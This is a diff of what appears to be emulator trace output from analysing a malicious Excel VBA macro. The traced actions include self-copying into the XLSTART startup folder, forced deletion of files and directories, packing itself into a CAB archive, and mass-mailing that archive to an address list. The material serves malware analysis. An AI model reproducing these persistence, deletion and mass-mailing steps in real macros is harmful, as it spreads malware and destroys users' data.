@@ -771,11 +771,11 @@ PCODE:ToDOLE:copymodule:162                      , HostAction        , ToVBProje
 PCODE:ToDOLE:copymodule:165                      , HostAction        , Kill(FName)
 PCODE:ToDOLE:Microsofthobby:175                  , HostAction        , Workbooks("k4.xls").Close(false)
 PCODE:ToDOLE:Microsofthobby:176                  , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
-PCODE:ToDOLE:Microsofthobby:176                  , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c attrib -S -h \"\"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"\"", vbMinimizedFocus)
+PCODE:ToDOLE:Microsofthobby:176                  , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c attrib -S -h \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"", vbMinimizedFocus)
 PCODE:ToDOLE:Microsofthobby:177                  , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
-PCODE:ToDOLE:Microsofthobby:177                  , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"\"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"\"", vbMinimizedFocus)
+PCODE:ToDOLE:Microsofthobby:177                  , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"", vbMinimizedFocus)
 PCODE:ToDOLE:Microsofthobby:178                  , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
-PCODE:ToDOLE:Microsofthobby:178                  , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c RD /S /Q \"\"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"\"", vbMinimizedFocus)
+PCODE:ToDOLE:Microsofthobby:178                  , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c RD /S /Q \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"", vbMinimizedFocus)
 PCODE:ToDOLE:Microsofthobby:183                  , StringValue       , MyFile -> "C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\k4.xls"
 PCODE:ToDOLE:Microsofthobby:183                  , HostAction        , ThisWorkbook.SaveCopyAs("C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\k4.xls")
 PCODE:ToDOLE:OpenDoor:195                        , FullEvaluation    , Fso -> CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
@@ -825,21 +825,21 @@ PCODE:ToDOLE:CreatCab_SendMail:529               , EnvEmulation      , CurDir() 
 PCODE:ToDOLE:CreatCab_SendMail:530               , HostAction        , ChDrive("C:\\")
 PCODE:ToDOLE:CreatCab_SendMail:531               , HostAction        , ChDir("C:\\Users\\Public\\Documents")
 PCODE:ToDOLE:CreatCab_SendMail:532               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
-PCODE:ToDOLE:CreatCab_SendMail:532               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c makecab /F \"\"C:\\Users\\Public\\Documents\\TEST.TXT\"\" /D COMPRESSIONTYPE=LZX /D COMPRESSIONMEMORY=21 /D CABINETNAMETEMPLATE=../86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da.CAB", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:532               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c makecab /F \"C:\\Users\\Public\\Documents\\TEST.TXT\" /D COMPRESSIONTYPE=LZX /D COMPRESSIONMEMORY=21 /D CABINETNAMETEMPLATE=../86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da.CAB", vbHide, 0)
 PCODE:ToDOLE:CreatCab_SendMail:535               , HostAction        , DoEvents()
 PCODE:ToDOLE:CreatCab_SendMail:538               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
-PCODE:ToDOLE:CreatCab_SendMail:538               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c RD /S /Q \"\"C:\\Users\\Public\\Documents\\disk1\"\"", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:538               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c RD /S /Q \"C:\\Users\\Public\\Documents\\disk1\"", vbHide, 0)
 PCODE:ToDOLE:CreatCab_SendMail:539               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
-PCODE:ToDOLE:CreatCab_SendMail:539               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"\"C:\\Users\\Public\\Documents\\TEST.txt\"\"", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:539               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"C:\\Users\\Public\\Documents\\TEST.txt\"", vbHide, 0)
 PCODE:ToDOLE:CreatCab_SendMail:540               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
-PCODE:ToDOLE:CreatCab_SendMail:540               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"\"C:\\Users\\Public\\Documents\\setup.rpt\"\"", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:540               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"C:\\Users\\Public\\Documents\\setup.rpt\"", vbHide, 0)
 PCODE:ToDOLE:CreatCab_SendMail:541               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
-PCODE:ToDOLE:CreatCab_SendMail:541               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"\"C:\\Users\\Public\\Documents\\setup.inf\"\"", vbHide, 0)
+PCODE:ToDOLE:CreatCab_SendMail:541               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"C:\\Users\\Public\\Documents\\setup.inf\"", vbHide, 0)
 PCODE:ToDOLE:CreatCab_SendMail:542               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
 PCODE:ToDOLE:CreatCab_SendMail:542               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c RD /S /Q E:\\sorce", vbHide, 0)
 PCODE:ToDOLE:CreatCab_SendMail:544               , HostAction        , fs[scripting.filesystemobject].CreateFolder("E:\\KK")
 PCODE:ToDOLE:CreatCab_SendMail:545               , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
-PCODE:ToDOLE:CreatCab_SendMail:545               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c MOVE /Y 86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da.CAB E:\\KK\"", vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:545               , HostAction        , WshShell[WScript.Shell].Run("C:\\Windows\\System32\\cmd.exe /c MOVE /Y 86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da.CAB E:\\KK\"", vbHide, 0)
 PCODE:ToDOLE:CreatCab_SendMail:546               , StringValue       , c4 -> "C:\\Users\\Public\\Documents"
 PCODE:ToDOLE:CreatCab_SendMail:546               , HostAction        , ChDir("C:\\Users\\Public\\Documents")
 PCODE:ToDOLE:CreatCab_SendMail:547               , CallEvaluation    , Massive_SendMail(Address_list, "86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da", (((("Dear all," & vbCrLf) & "86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da") & vbCrLf) & "FYI"), "", "E:\\KK\\86aaf98415740a53d11d2793f3579d8b115a6d14864b108ff915102d69da.CAB")
